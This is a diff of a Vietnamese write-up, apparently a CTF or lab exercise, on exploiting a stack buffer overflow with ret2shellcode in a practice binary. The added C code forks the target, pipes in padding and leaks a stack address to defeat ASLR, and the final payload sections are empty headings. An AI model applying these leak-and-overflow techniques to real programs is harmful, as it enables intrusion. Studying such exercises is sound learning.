@@ -161,7 +161,7 @@ Ret2shellcode cần leak trong trường hợp này là việc dựa vào lỗ h
 
 ### 3.2 Vì sao bài này lại cần đến việc leak địa chỉ của ngăn xếp?
 
-Giả thuyết là vì cơ chế làm rối địa chỉ. Cụ thể, do các con trỏ/thanh ghi CPU trỏ tới vùng nhớ (ngăn xếp, heap, thư viện, binary) nên chúng sẽ bị làm rối địa chỉ bởi cơ chế ASLR trên linux. Do đó, dù lỗ hổng tràn bộ đệm cho phép điều khiển luồng thực thi, song sự hiện diện của cơ chế này khiến địa chỉ đích không thể được xác định trước nếu thiếu thông tin rò rỉ từ ngăn xếp. tôi sẽ phân tích sâu hơn để đối chiếu với điều này tại các chương sau.
+Giả thuyết là vì cơ chế làm rối địa chỉ. Cụ thể, do các con trỏ/thanh ghi CPU trỏ tới vùng nhớ (ngăn xếp, heap, thư viện, binary) nên chúng sẽ bị làm rối địa chỉ bởi cơ chế ASLR trên linux. Do đó, dù lỗ hổng tràn bộ đệm cho phép điều khiển luồng thực thi, song sự hiện diện của cơ chế này khiến địa chỉ đích không thể được xác định trước nếu thiếu thông tin rò rỉ từ ngăn xếp. Tôi sẽ phân tích sâu hơn để đối chiếu với điều này tại các chương sau.
 
 ### 3.3 Cấu trúc chuỗi của Ret2shellcode trong trường hợp này
 
@@ -234,7 +234,7 @@ Phần này, tôi sẽ xem sơ qua trước cách thức chương trình mục t
 	<b>Hình 4.2a: khám phá sơ qua với decompiler Ghidra.</b>
 </p>
 
-Đầu tiên là hàm `init()`, có chức năng vùng nhớ đệm, tôi bỏ qua nó vì không phải mục tiêu chính. Kế tiếp là một vòng lặp vô hạn và tham số tùy chọn, nếu đúng `1` hoặc `2` thì gọi hàm tương ứng, không thì thoát vòng lặp lẫn chương trình. tôi sẽ khám phá thêm bên trong hai hàm ấy là gì:
+Đầu tiên là hàm `init()`, có chức năng vùng nhớ đệm, tôi bỏ qua nó vì không phải mục tiêu chính. Kế tiếp là một vòng lặp vô hạn và tham số tùy chọn, nếu đúng `1` hoặc `2` thì gọi hàm tương ứng, không thì thoát vòng lặp lẫn chương trình. Tôi sẽ khám phá thêm bên trong hai hàm ấy là gì:
 
 <table>
 <tr>
@@ -355,7 +355,7 @@ Phần này sẽ phân tích lỗi tràn bộ đệm trong hàm `get_wish()`, đ
 	<b>Hình 4.3.2a: breakpoint và chạy đến API read() trong hàm get_wish().</b>
 </p>
 
-kết quả cho thấy, trình gỡ lỗi đang dừng tại `read()` và nhìn kỹ nó cho phép đọc đến `0x220` tương ứng `544` byte mà vùng nhớ đệm tại hàm này chỉ `512` byte. tôi sẽ tiếp tục thực thi hàm và dùng `pwn cyclic` để truyền vào `544` byte vào xem chuyện gì xảy ra:
+kết quả cho thấy, trình gỡ lỗi đang dừng tại `read()` và nhìn kỹ nó cho phép đọc đến `0x220` tương ứng `544` byte mà vùng nhớ đệm tại hàm này chỉ `512` byte. Tôi sẽ tiếp tục thực thi hàm và dùng `pwn cyclic` để truyền vào `544` byte vào xem chuyện gì xảy ra:
 
 <a id="hinh-431-send4"></a>
 
@@ -393,7 +393,7 @@ như thế, tôi đã hoàn tất xây dựng mô hình. Kế tiếp, cần ph�
 
 ### 5.2 Khởi tạo tiến trình con và bidirectional I/O
 
-Nối tiếp mục trước, sau khi vẽ nên sơ đồ ngăn xếp và tìm được hướng đi. tôi sẽ triển khai nó thành một phần cơ chế trong chương trình khai thác, mở đầu là cơ chế khởi tạo tiến trình con và giao tiếp hai chiều, bởi vì khi thực hiện khai thác một chương trình, đặc biệt để lấy quyền truy cập lệnh, cần có hai đầu giao tiếp (gửi đi yêu cầu và nhận lại kết quả), nếu không thì chỉ có thể thực thi được đoạn shellcode nhưng không thể điều khiển lẫn tăng tối đa cơ hội kiểm soát khi đã khai thác thành công, nên việc khởi tạo cơ chế này ngay khi mở đầu là điều vô cùng quan trọng và cần thiết.
+Nối tiếp mục trước, sau khi vẽ nên sơ đồ ngăn xếp và tìm được hướng đi. Tôi sẽ triển khai nó thành một phần cơ chế trong chương trình khai thác, mở đầu là cơ chế khởi tạo tiến trình con và giao tiếp hai chiều, bởi vì khi thực hiện khai thác một chương trình, đặc biệt để lấy quyền truy cập lệnh, cần có hai đầu giao tiếp (gửi đi yêu cầu và nhận lại kết quả), nếu không thì chỉ có thể thực thi được đoạn shellcode nhưng không thể điều khiển lẫn tăng tối đa cơ hội kiểm soát khi đã khai thác thành công, nên việc khởi tạo cơ chế này ngay khi mở đầu là điều vô cùng quan trọng và cần thiết.
 
 Để thực hiện được nó, tôi sẽ khởi tạo trước tiến trình để chạy chương trình mục tiêu, thành lập đường ống bởi API `pipe()` cho giao tiếp hai chiều:
 
@@ -528,6 +528,7 @@ dựa vào kết quả, tôi đã xác định địa chỉ của saved RBP là 
 Khi đã có đủ dữ liệu cần thiết, bước tiếp theo tôi cần lập trình nên cơ chế cung cấp padding và lấy địa chỉ bị rò rỉ tại saved RBP:
 
 ```c
+	int offset = 0x50;
 	int len = strlen("What's your name?\n>\nHello \n"); /*tập hợp để đếm số
                                                           chuỗi output của
                                                           chương trình.*/
@@ -564,6 +565,32 @@ Khi đã có đủ dữ liệu cần thiết, bước tiếp theo tôi cần l�
 	uint64_t byte_leak[8] = {0};
 	n = read(pipe_to_parent[0], byte_leak, 6);
 	if(n != 6){fprintf(stderr, "\n[ERR] Ko doc du 6 byte\n"); return -1;}
+
+	//little endian lại thành một địa chỉ hoàn chỉnh của ngăn xếp.
+	uint64_t stack_leak[8];
+	memcpy(&stack_leak, byte_leak, 6);
+	//*stack_leak -= 0x220; // target = leak - 0x220
+	printf("[+] Parent stack variable: %p\n",(void *)&stack_leak);
+	printf("[+] Stack leaked = 0x");
+	/*Bài học: in địa chỉ đúng hay không tùy thuộc vào cách làm việc khi trích xuất mảng*/
+
+	for(int po = 0; po < 8; po++){ //in địa chỉ
+		printf("%lx",stack_leak[po]);
+	}
+
+	//...code
+
+	//đọc và ghi tham số thứ 2
+	while(1){
+		n = read(pipe_to_parent[0], tmp, sizeof(tmp) - 1);
+		if(n < 0){perror("[ERR] Failed reading: "); break;}
+		tmp[n] = 0;
+		if(strstr(tmp, "> ") != NULL) break;
+	}
+
+	n = write(pipe_to_child[1], "2\n", 2);
+	if(n < 0){perror("[ERR] Failed sent argument 2 into the target program: "); return -1;}
+	printf(GREEN "[+] Sent argument 2 into the target program sucessfully\n" RESET);
 ```
 
 **Cơ chế hoạt động:** tạo padding có độ dài `0x50` byte với `memset()` và một biến đếm `len` với hàm đếm `strlen()` để có dữ liệu số ký tự mà tiến trình con trả về sau khi cung cấp tải trọng, nó có tác dụng tăng sức chứa của vùng nhớ đệm `buf` tương ứng phù hợp cho thuật toán dọn dẹp các chuỗi không cần thiết. Hai thành phần này liên kết với nhau, đầu tiên nó sẽ cung cấp tải trọng vào để đúng khoảng cách `0x50` đến saved RBP, song biến `len` sẽ được cung cấp chuỗi tương ứng đầu ra phản hồi của tiến tình con với chuỗi nhập vào thông qua ống, như thế dữ liệu được minh họa như sơ đồ:
@@ -577,7 +604,7 @@ Hello AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
 
 vai trò của biến `len` là chứa kết quả của chuỗi `"What's your name?\n>\nHello \n"`, nghĩa là chuỗi phản hồi từ tiến trình con truyền sang ống. Nó chỉ đảm nhiệm cho những ký tự có độ khác nhau (entropy) cần dọn dẹp. Liên hệ đến cơ chế dọn dẹp, chúng là một vòng lặp với điều kiện `total < offset`, trong đó có hàm đọc `read()` để khai thác hết dữ liệu trả về từ tiến trình con truyền sang ống `pipe_to_parent[0]` và lưu vào trong vùng nhớ đệm `buf`. Độ lớn của `buf` cần phải khai báo đúng và chính xác số lượng của mảng, nếu không sẽ trở thành nguyên nhân đủ để cho cả một chuỗi khai thác thất bại do đọc vượt mức cần thiết tại chuỗi trả về.
 
-Khi quá trình dọn dẹp (lưu hết chuỗi trả về không cần thiết vào mảng `buf`) hoàn tất, trong ống chỉ còn 6 byte và đó chính là các dữ liệu đã bị rò rỉ tại vùng nhớ saved RBP trên ngăn xếp, lúc này mới có thể đọc và lưu dữ liệu này. Với cơ chế thực hiện đọc, chúng khai báo một vùng nhớ đệm có 8 byte `byte_leak[8] = {0}` và mặc định chúng chứa `0`, song hàm đọc `read()` sẽ thực hiện khai thác 6 byte rò rỉ từ tiến trình con thông qua ống `pipe_to_parent[0]` vào vùng đệm ấy, nếu giá trị khác `6` thì in lỗi. Do đó, nếu quá trình này hoàn tất, sẽ đủ yêu cầu cho việc tính toán địa chỉ thật để vượt qua cơ chế làm rối địa chỉ.
+Khi quá trình dọn dẹp (lưu hết chuỗi trả về không cần thiết vào mảng `buf`) hoàn tất, trong ống chỉ còn 6 byte và đó chính là các dữ liệu đã bị rò rỉ tại vùng nhớ saved RBP trên ngăn xếp, lúc này mới có thể đọc và lưu dữ liệu này. Với cơ chế thực hiện đọc, chúng khai báo một vùng nhớ đệm có 8 byte `byte_leak[8] = {0}` và mặc định chúng chứa `0`, song hàm đọc `read()` sẽ thực hiện khai thác 6 byte rò rỉ từ tiến trình con thông qua ống `pipe_to_parent[0]` vào vùng đệm ấy, nếu giá trị khác `6` thì in lỗi và truyền tiếp tham số 2 vào chương trình mục tiêu. Do đó, nếu quá trình này hoàn tất, sẽ đủ yêu cầu cho việc tính toán địa chỉ thật để vượt qua cơ chế làm rối địa chỉ.
 
 ### 5.5 Tính toán địa chỉ và gia công tải trọng khai thác
 
@@ -595,12 +622,125 @@ address_leaked - address = offset
 
 **Trong đó:**
 - `address_leaked`: địa chỉ đã rò rỉ, trường hợp này là kết quả 6 byte sau khi cung cấp tải trọng vào hàm `get_name()` có lỗi vượt biên vùng nhớ đệm.
-- `address`: địa chỉ khi gỡ lỗi, trường hợp này thuộc về ngăn xếp. Vì khi địa chỉ bị rò rỉ, chương trình khai thác có hành vi và tái chế lại theo little endian nhắm đến ngăn xếp, hơn nữa vùng nhớ đệm và tải trọng được tính toán cung cấp vào đều có mục tiêu trên đó. Nên phải lấy địa chỉ đúng với môi trường tương ứng với dữ liệu bị rò rỉ.
+- `address`: địa chỉ khi gỡ lỗi, trường hợp này thuộc về ngăn xếp. Vì khi địa chỉ bị rò rỉ, chương trình khai thác có hành vi và tái chế lại theo little endian nhắm đến ngăn xếp. Nên phải lấy địa chỉ đúng với môi trường tương ứng với dữ liệu bị rò rỉ.
 - `offset`: đây là khoảng cách tĩnh.
 
-vì thế, tôi đã nội suy nên phương trình tính được khoảng cách, bước tiếp theo cần xác định địa chỉ `address` trong ngăn xếp cho việc tính toán. Tuy nhiên, có một vấn đề rất khó khăn, chương trình khai thác vẫn chưa được hoàn thiện, song với khát vọng của mục tiêu lại yêu cầu biết khoảng cách tĩnh, mà điều này lại cần đến một chương trình đã hoàn tất quá trình gửi tải trọng chứa shellcode vào trong hàm `get_wish()` hoặc tôi sẽ không thể biết được nó nằm ở đâu trong ngăn xếp.
+Vì thế, tôi đã nội suy nên phương trình tính được khoảng cách, bước tiếp theo cần xác định địa chỉ `address` trong ngăn xếp cho việc tính toán. Để xác định được `address`, tôi sẽ gỡ lỗi trong hàm `get_wish()` sau khi gọi `read()`, lấy hiệu địa chỉ bộ đệm và dữ liệu rò rỉ thì có thể suy ra khoảng cách tĩnh giữa chúng, vì khi cung cấp tải trọng khai thác, vị trí shellcode nằm ngay vùng đầu của bộ đệm - nên truy cập vào vùng ấy sẽ tạo cơ hội cho việc thực thi cao hơn.
 
-Để khắc phục vấn đề này, tôi đặt ra một giả thuyết liên quan đến kỹ thuật tính toán gián tiếp để suy ra khoảng cách tĩnh, cách thức thực hiện rằng thu thập dữ liệu rò rỉ sau khi cung cấp tải trọng vào hàm `get_name()` và địa chỉ của vùng đệm tại hàm `get_wish()`, tính toán khoảng cách từ dữ liệu rò rỉ ấy tới vùng đệm và dựa vào các lý thuyết tại các mục ([3.3](#33-cấu-trúc-chuỗi-của-ret2shellcode-trong-trường-hợp-này),[3.4](#34-ngăn-xếp-như-thế-nào-khi-cấu-trúc-ấy-được-thực-thi),[5.1](#51-phân-tích-và-gia-công-mô-hình-ngan-xep)) để suy nên khoảng cách thật mà tôi cần tìm.
+Để làm được điều đó, tôi cần chêm cơ chế gửi tín hiệu dừng trước khi tiến trình con kịp gọi hàm `execl()`, bởi vì chúng tạo thời gian cho trình gỡ lỗi, đồng thời cần phải sử dụng trước đoạn mã để phục vụ cho công việc này:
+
+```c
+#define _GNU_SOURCE
+#include <stdio.h>
+#include <string.h>
+#include <unistd.h>
+#include <signal.h>
+#include <stdint.h>
+#include <sys/wait.h>
+
+#define RESET   "\033[0m"
+#define YELLOW     "\033[33m"
+#define GREEN 	"\033[92m"
+
+int main(void){
+
+	int pipe_to_child[2]; //khởi tạo hai ống pipe.
+	int pipe_to_parent[2];
+
+	pipe(pipe_to_child);
+	pipe(pipe_to_parent);
+
+	pid_t process = fork(); //khởi tạo tiến trình.
+	printf("[+] Process %d has been created\n", process);
+
+	if(process == 0){
+		//child
+		close(pipe_to_child[1]);
+		close(pipe_to_parent[0]);
+
+		dup2(pipe_to_child[0], 0);
+		dup2(pipe_to_parent[1], 1);
+
+		close(pipe_to_child[0]);
+		close(pipe_to_parent[1]);
+
+		execl("./bof6", "./bof6", (char*)NULL);
+	}
+
+	close(pipe_to_child[0]);
+	close(pipe_to_parent[1]);
+
+	printf("[*] PID process: %d\n", process);
+
+	//đọc và tự động điền tham số vào.
+	int offset = 0x50;
+	char tmp[1024]; int n;
+	while(1){
+		n = read(pipe_to_parent[0], tmp, sizeof(tmp) - 1);
+		if(n < 0){perror("[ERR] Failed reading: "); break;}
+		tmp[n] = 0;
+		if(strstr(tmp, "> ") != NULL)break;
+	}
+	n = write(pipe_to_child[1], "1\n", 2);
+	if(n < 0){perror("[ERR] Failed sent argument 1 into the target program: "); return -1;}
+	printf(GREEN "[+] Send '1' into the program target sucessfully\n" RESET);
+
+	int len = strlen("What's your name?\n>\nHello \n"); /*tập hợp để đếm số
+                                                          chuỗi output của
+                                                          chương trình.*/
+	printf("Len will clean: %d\n", len);
+
+	//khởi tạo padding 'A'
+	char buf[0x50+len];
+	memset(buf, 'A', offset);
+
+	n = write(pipe_to_child[1], buf, offset);
+	if(n < 0){perror("[ERR] Failed sent padding 'A' into the target program: "); return -1;}
+	printf(GREEN "[+] Sent %d byte 'A' into the program target sucessfully\n" RESET, offset);
+
+	//đọc dọn dẹp 0x50 byte 'A'
+	int total = 0;
+	while(total < offset){
+		n = read(pipe_to_parent[0], buf + total, sizeof(buf) - total - 1); 
+        /*Bài học: khi read() đã đọc ký tự trong ống,
+          nó sẽ không còn trong đấy nữa vì đã được đọc
+          sang bộ đệm tạm. Giống máy hút.*/
+		if(n <= 0) break;
+		total += n;
+	}
+
+	printf(YELLOW "[+] Information (n = %d, total = %d)"
+                   "of buffer after clean the pipe_to_parent: "
+           RESET "'{", n,total);
+	for(int a = 0; a < total; a++){
+		printf("%c",buf[a]);
+	}
+	printf("'}\n");
+
+	//đọc 6byte
+	uint64_t byte_leak[8] = {0};
+	n = read(pipe_to_parent[0], byte_leak, 6);
+	if(n != 6){fprintf(stderr, "\n[ERR] Ko doc du 6 byte\n"); return -1;}
+
+	//đọc và ghi tham số thứ 2
+	while(1){
+		n = read(pipe_to_parent[0], tmp, sizeof(tmp) - 1);
+		if(n < 0){perror("[ERR] Failed reading: "); break;}
+		tmp[n] = 0;
+		if(strstr(tmp, "> ") != NULL) break;
+	}
+
+	n = write(pipe_to_child[1], "2\n", 2);
+	if(n < 0){perror("[ERR] Failed sent argument 2 into the target program: "); return -1;}
+	printf(GREEN "[+] Sent argument 2 into the target program sucessfully\n" RESET);
+
+	close(pipe_to_child[1]);
+	close(pipe_to_parent[0]);
+	waitpid(process, NULL, 0); //nếu debug thì đây là quan trọng, nếu không thu hồi thì sẽ gây SIGHUP trên GDB
+
+	return 0;
+}
+```
 
 ### 5.6 Gửi payload và khởi tạo bidirectional I/O relay giao tiếp với chương trình mục tiêu
 ### 5.7 Lắp ráp thành mã khai thác hoàn chỉnh
